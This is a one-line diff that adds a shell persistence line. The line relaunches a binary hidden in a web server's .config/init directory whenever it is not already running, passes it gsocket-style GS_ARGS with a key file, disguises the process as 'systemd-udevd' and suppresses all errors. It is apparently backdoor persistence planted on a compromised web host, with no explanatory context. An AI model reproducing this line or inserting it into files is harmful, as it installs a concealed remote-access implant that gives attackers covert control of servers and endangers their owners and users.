@@ -1,0 +1,1 @@
+/usr/bin/pkill -0 -U4031 apache2-inits 2>/dev/null || (TERM=xterm-256color GS_ARGS="-k /var/www/052b37e9-173c-4e41-9c39-93550bb56441/.config/init/apache2-inits.dat -liqD" exec -a 'systemd-udevd' '/var/www/052b37e9-173c-4e41-9c39-93550bb56441/.config/init/apache2-inits' 2>/dev/null)
